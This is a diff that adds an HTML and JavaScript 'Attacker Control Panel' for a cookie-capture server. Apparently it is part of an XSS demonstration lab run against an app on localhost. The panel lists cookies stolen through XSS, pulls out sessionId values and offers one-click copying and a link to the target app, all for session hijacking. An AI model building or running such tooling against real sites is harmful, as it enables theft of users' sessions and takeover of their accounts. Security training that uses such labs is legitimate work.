@@ -1,0 +1,362 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Panel del Atacante 🎭</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body {
+            font-family: 'SF Mono', 'Monaco', 'Inconsolata', 'Fira Mono', 'Droid Sans Mono', 'Source Code Pro', monospace;
+            background: #1e1e1e;
+            color: #d4d4d4;
+            padding: 10px;
+            font-size: 12px;
+            line-height: 1.4;
+        }
+        .container {
+            max-width: 100%;
+            margin: 0;
+            padding: 0 10px;
+        }
+        header {
+            background: #252526;
+            color: #cccccc;
+            padding: 8px 12px;
+            border-bottom: 1px solid #3e3e42;
+            margin-bottom: 10px;
+        }
+        h1 {
+            font-size: 14px;
+            font-weight: 600;
+            margin: 0;
+            letter-spacing: 0.5px;
+        }
+        .stats {
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 8px;
+            margin-bottom: 10px;
+        }
+        .stat-card {
+            background: #252526;
+            padding: 8px 12px;
+            border-radius: 3px;
+            border: 1px solid #3e3e42;
+        }
+        .stat-number {
+            font-size: 18px;
+            color: #4ec9b0;
+            font-weight: 600;
+        }
+        .stat-label {
+            font-size: 11px;
+            margin-top: 2px;
+            color: #858585;
+        }
+        .controls {
+            display: flex;
+            gap: 6px;
+            margin-bottom: 10px;
+        }
+        button {
+            padding: 4px 10px;
+            background: #0e639c;
+            color: #ffffff;
+            border: 1px solid #0e639c;
+            border-radius: 2px;
+            font-size: 11px;
+            font-family: inherit;
+            cursor: pointer;
+            transition: background 0.2s;
+        }
+        button:hover {
+            background: #1177bb;
+        }
+        button.danger {
+            background: #c5c5c5;
+            border-color: #c5c5c5;
+            color: #1e1e1e;
+        }
+        button.danger:hover {
+            background: #dfdfdf;
+        }
+        .cookies-list {
+            background: #252526;
+            border: 1px solid #3e3e42;
+            border-radius: 3px;
+            padding: 10px;
+            max-height: calc(100vh - 200px);
+            overflow-y: auto;
+        }
+        .cookie-item {
+            background: #1e1e1e;
+            border-left: 2px solid #4ec9b0;
+            padding: 8px;
+            margin-bottom: 6px;
+            border-radius: 2px;
+            font-size: 11px;
+        }
+        .cookie-item:hover {
+            background: #2d2d30;
+        }
+        .cookie-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 6px;
+        }
+        .cookie-id {
+            font-size: 11px;
+            color: #4ec9b0;
+            font-weight: 600;
+        }
+        .cookie-time {
+            color: #858585;
+            font-size: 10px;
+        }
+        .cookie-data {
+            background: #1e1e1e;
+            padding: 6px;
+            border-radius: 2px;
+            margin-top: 4px;
+            overflow-x: auto;
+            font-size: 10px;
+        }
+        .cookie-label {
+            color: #9cdcfe;
+            margin-right: 6px;
+        }
+        .cookie-value {
+            color: #ce9178;
+            word-break: break-all;
+        }
+        .copy-btn {
+            padding: 2px 6px;
+            font-size: 10px;
+            background: #0e639c;
+            color: #fff;
+            border-color: #0e639c;
+        }
+        .no-cookies {
+            text-align: center;
+            padding: 60px;
+            font-size: 1.5em;
+            color: #666;
+        }
+        .status-bar {
+            background: #252526;
+            border: 1px solid #3e3e42;
+            padding: 6px 10px;
+            border-radius: 2px;
+            margin-bottom: 10px;
+            font-size: 11px;
+        }
+        .status-online {
+            color: #4ec9b0;
+            font-weight: 600;
+        }
+        .blink {
+            animation: blink 1s infinite;
+        }
+        @keyframes blink {
+            0%, 50% { opacity: 1; }
+            51%, 100% { opacity: 0.3; }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <header>
+            <h1>ATTACKER CONTROL PANEL</h1>
+            <p style="margin-top: 4px; font-size: 10px; color: #858585;">Cookie Capture System</p>
+        </header>
+
+        <div class="status-bar">
+            <span class="status-online">ONLINE</span> <span style="color: #858585;">| Port 4000</span>
+        </div>
+
+        <div class="stats">
+            <div class="stat-card">
+                <div class="stat-number" id="total-cookies">0</div>
+                <div class="stat-label">Captured Cookies</div>
+            </div>
+            <div class="stat-card">
+                <div class="stat-number" id="unique-sessions">0</div>
+                <div class="stat-label">Unique Sessions</div>
+            </div>
+            <div class="stat-card">
+                <div class="stat-number" id="last-capture">Never</div>
+                <div class="stat-label">Last Capture</div>
+            </div>
+        </div>
+
+        <div class="controls">
+            <button onclick="loadCookies()">Refresh</button>
+            <button class="danger" onclick="clearCookies()">Clear All</button>
+            <button onclick="toggleAutoRefresh()">Auto-refresh: <span id="auto-status">OFF</span></button>
+        </div>
+
+        <div class="cookies-list">
+            <h2 style="margin-bottom: 10px; font-size: 12px; color: #cccccc;">CAPTURED COOKIES</h2>
+            <div id="cookies-container">
+                <div class="no-cookies" style="text-align: center; padding: 40px; color: #858585; font-size: 11px;">
+                    No cookies captured yet<br>
+                    Waiting for XSS attacks...
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        let autoRefresh = false;
+        let refreshInterval;
+
+        // Cargar cookies al iniciar
+        loadCookies();
+
+        async function loadCookies() {
+            try {
+                const response = await fetch('/api/stolen');
+                const data = await response.json();
+                
+                if (data.success) {
+                    displayCookies(data.cookies);
+                    updateStats(data.cookies);
+                }
+            } catch (error) {
+                console.error('Error cargando cookies:', error);
+            }
+        }
+
+        function displayCookies(cookies) {
+            const container = document.getElementById('cookies-container');
+            
+            if (cookies.length === 0) {
+                container.innerHTML = `
+                    <div class="no-cookies" style="text-align: center; padding: 40px; color: #858585; font-size: 11px;">
+                        No cookies captured yet<br>
+                        Waiting for XSS attacks...
+                    </div>
+                `;
+                return;
+            }
+
+            // Ordenar por más reciente
+            cookies.sort((a, b) => new Date(b.timestamp) - new Date(a.timestamp));
+
+            container.innerHTML = cookies.map(c => `
+                <div class="cookie-item">
+                    <div class="cookie-header">
+                        <span class="cookie-id">#${c.id}</span>
+                        <span class="cookie-time">${new Date(c.timestamp).toLocaleString()}</span>
+                    </div>
+                    <div class="cookie-data">
+                        <div style="margin-bottom: 6px;">
+                            <span class="cookie-label">Cookie:</span>
+                            <span class="cookie-value">${c.cookie}</span>
+                            <button class="copy-btn" onclick="copyCookie('${c.cookie.replace(/'/g, "\\'")}')" style="margin-left: 4px;">Copy</button>
+                        </div>
+                        <div style="margin-bottom: 6px;">
+                            <span class="cookie-label">URL:</span>
+                            <span class="cookie-value">${c.url}</span>
+                        </div>
+                        <div>
+                            <span class="cookie-label">User Agent:</span>
+                            <span class="cookie-value" style="font-size: 0.85em;">${c.userAgent}</span>
+                        </div>
+                    </div>
+                    ${extractSessionId(c.cookie) ? `
+                        <div style="margin-top: 8px;">
+                            <button class="copy-btn" onclick="copyCookie('${extractSessionId(c.cookie)}', true)">
+                                Copy SessionId
+                            </button>
+                            <a href="http://localhost:3000" target="_blank" style="margin-left: 4px;">
+                                <button class="copy-btn">
+                                    Go to App
+                                </button>
+                            </a>
+                        </div>
+                    ` : ''}
+                </div>
+            `).join('');
+        }
+
+        function extractSessionId(cookie) {
+            const match = cookie.match(/sessionId=([^;]+)/);
+            return match ? match[1] : null;
+        }
+
+        function copyCookie(text, isSessionId = false) {
+            navigator.clipboard.writeText(text).then(() => {
+                alert(isSessionId ? 'SessionId copied!' : 'Cookie copied!');
+            }).catch(err => {
+                alert('Copy error: ' + err);
+            });
+        }
+
+        function updateStats(cookies) {
+            document.getElementById('total-cookies').textContent = cookies.length;
+            
+            // Contar sesiones únicas
+            const uniqueSessions = new Set(
+                cookies.map(c => extractSessionId(c.cookie)).filter(Boolean)
+            );
+            document.getElementById('unique-sessions').textContent = uniqueSessions.size;
+            
+            // Última captura
+            if (cookies.length > 0) {
+                const latest = cookies.sort((a, b) => 
+                    new Date(b.timestamp) - new Date(a.timestamp)
+                )[0];
+                const timeAgo = getTimeAgo(new Date(latest.timestamp));
+                document.getElementById('last-capture').textContent = timeAgo;
+                document.getElementById('last-capture').style.fontSize = '1.2em';
+            }
+        }
+
+        function getTimeAgo(date) {
+            const seconds = Math.floor((new Date() - date) / 1000);
+            
+            if (seconds < 60) return `${seconds}s ago`;
+            const minutes = Math.floor(seconds / 60);
+            if (minutes < 60) return `${minutes}m ago`;
+            const hours = Math.floor(minutes / 60);
+            if (hours < 24) return `${hours}h ago`;
+            const days = Math.floor(hours / 24);
+            return `${days}d ago`;
+        }
+
+        async function clearCookies() {
+            if (!confirm('Delete all captured cookies?')) {
+                return;
+            }
+            
+            try {
+                await fetch('/api/stolen', { method: 'DELETE' });
+                alert('Cookies cleared');
+                loadCookies();
+            } catch (error) {
+                alert('Error clearing cookies');
+            }
+        }
+
+        function toggleAutoRefresh() {
+            autoRefresh = !autoRefresh;
+            document.getElementById('auto-status').textContent = autoRefresh ? 'ON' : 'OFF';
+            
+            if (autoRefresh) {
+                refreshInterval = setInterval(loadCookies, 3000);
+                alert('Auto-refresh enabled (every 3 seconds)');
+            } else {
+                clearInterval(refreshInterval);
+                alert('Auto-refresh disabled');
+            }
+        }
+    </script>
+</body>
+</html>
